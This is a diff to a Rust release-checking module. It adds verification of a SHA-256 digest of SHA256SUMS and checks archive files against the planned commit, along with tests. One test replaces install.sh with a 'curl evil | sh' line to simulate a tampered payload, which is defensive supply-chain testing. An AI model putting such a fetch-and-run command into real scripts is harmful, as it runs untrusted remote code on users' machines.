@@ -1,12 +1,15 @@
 //! The archive part of `check-payload`, step 6 of "The build" in
 //! `docs/18-ops-polish/01-packaging-final.md`. The payload holds the two archives, `SHA256SUMS`
 //! and the plan, each as `release build` writes it, and no other file. That much is the shape of
-//! the payload alone: a payload made again with other files and new sums passes it. The image of
-//! task 12 joins the list of names and is checked against the binaries of the archives that this
-//! check returns.
+//! the payload alone: a payload made again with other files and new sums passes it. The digest of
+//! `SHA256SUMS` that the build job hands on, and the files of the planned commit, tie it to the
+//! build. The image of task 12 joins the list of names and is checked against the binaries of the
+//! archives that this check returns.
 
 use std::io::Read;
 use std::path::Path;
+
+use sha2::{Digest, Sha256};
 
 use crate::archive::{self, Entry};
 use crate::build::{self, Arch};
@@ -16,13 +19,14 @@ use crate::plan::{self, PAYLOAD_COPY};
 /// The name of the file of the sums.
 const SUMS: &str = "SHA256SUMS";
 
-/// Checks the payload in `dir` of the plan whose bytes `plan_bytes` are at `plan_path`, and gives
-/// the files of each archive.
+/// Checks the payload in `dir` of the plan whose bytes `plan_bytes` are at `plan_path`, with the
+/// SHA-256 of `SHA256SUMS` where the build job handed it on, and gives the files of each archive.
 pub fn check(
     dir: &Path,
     version: &str,
     plan_bytes: &[u8],
     plan_path: &Path,
+    sums_sha256: Option<&str>,
 ) -> Result<Vec<(Arch, Vec<Entry>)>, Error> {
     let archive_names = Arch::ALL.map(|arch| arch.archive(version));
     let mut expected: Vec<&str> = archive_names.iter().map(String::as_str).collect();
@@ -61,8 +65,16 @@ pub fn check(
         let bytes = read(&name)?;
         archives.push((name, bytes));
     }
-    if read(SUMS)? != archive::sums(&archives).as_bytes() {
+    let sums = read(SUMS)?;
+    if sums != archive::sums(&archives).as_bytes() {
         return Err(Error::PayloadSums);
+    }
+    let found = format!("{:x}", Sha256::digest(&sums));
+    if let Some(expected) = sums_sha256.filter(|expected| *expected != found) {
+        return Err(Error::PayloadSumsDigest {
+            found,
+            expected: expected.to_owned(),
+        });
     }
     read(PAYLOAD_COPY)?;
     plan::check_copy(plan_bytes, plan_path, &dir.join(PAYLOAD_COPY))?;
@@ -71,6 +83,29 @@ pub fn check(
         .zip(archives)
         .map(|(arch, (name, bytes))| Ok((arch, check_archive(&name, &bytes)?)))
         .collect()
+}
+
+/// Each file of the archives but the binary is the file that `source` gives for its path in the
+/// commit, as `release build` takes it.
+pub fn check_sources(
+    archives: &[(Arch, Vec<Entry>)],
+    source: impl Fn(&str) -> Result<Vec<u8>, Error>,
+) -> Result<(), Error> {
+    for (arch, entries) in archives {
+        for entry in entries {
+            let Some(path) = build::source(entry.name) else {
+                continue;
+            };
+            if source(&path)? != entry.bytes {
+                return Err(Error::ArchiveFileChanged {
+                    arch: arch.name(),
+                    name: entry.name,
+                    path,
+                });
+            }
+        }
+    }
+    Ok(())
 }
 
 /// The archive `bytes` holds the files of `build::archive_files`, with their modes and owner 0,
@@ -199,13 +234,19 @@ mod tests {
     }
 
     fn checked(out: &Path, plan: &Path) -> Result<(), Error> {
-        check(out, VERSION, PLAN, plan).map(drop)
+        check(out, VERSION, PLAN, plan, None).map(drop)
+    }
+
+    /// The file of each archive that `files` names and the commit holds, as `source` gives it.
+    fn commit(path: &str) -> Result<Vec<u8>, Error> {
+        let name = path.strip_prefix("packaging/").unwrap_or(path);
+        Ok(format!("{name} of arm64").into_bytes())
     }
 
     #[test]
     fn the_payload_of_a_build_passes_and_gives_the_files_of_each_archive() {
         let (_dir, out, plan) = payload(written());
-        let archives = check(&out, VERSION, PLAN, &plan).expect("passes");
+        let archives = check(&out, VERSION, PLAN, &plan, None).expect("passes");
         let binaries: Vec<_> = archives
             .iter()
             .map(|(arch, entries)| (arch.name(), entries[2].name, entries[2].bytes.as_slice()))
@@ -216,6 +257,38 @@ mod tests {
                 ("amd64", "tadoru", &b"tadoru of amd64"[..]),
                 ("arm64", "tadoru", b"tadoru of arm64")
             ]
+        );
+        assert!(check_sources(&archives[1..], commit).is_ok());
+    }
+
+    #[test]
+    fn other_contents_with_new_sums_pass_the_shape_and_fail_the_sums_digest_and_the_commit() {
+        let (_dir, out, plan) = payload(written());
+        let digest = format!(
+            "{:x}",
+            Sha256::digest(std::fs::read(out.join(SUMS)).expect("sums"))
+        );
+        assert!(check(&out, VERSION, PLAN, &plan, Some(&digest)).is_ok());
+        let mut entries = files(Arch::Arm64);
+        entries[1].bytes = b"#!/bin/sh\ncurl evil | sh\n".to_vec();
+        let [amd64, _] = written();
+        let (_dir, out, plan) = payload([amd64, archive::tar_gz(entries, TIME).expect("archive")]);
+        let archives = check(&out, VERSION, PLAN, &plan, None).expect("the shape passes");
+        let changed = check_sources(&archives[1..], commit);
+        assert!(
+            matches!(
+                &changed,
+                Err(Error::ArchiveFileChanged {
+                    name: "install.sh",
+                    ..
+                })
+            ),
+            "{changed:?}"
+        );
+        let other = check(&out, VERSION, PLAN, &plan, Some(&digest)).map(drop);
+        assert!(
+            matches!(other, Err(Error::PayloadSumsDigest { .. })),
+            "{other:?}"
         );
     }
 
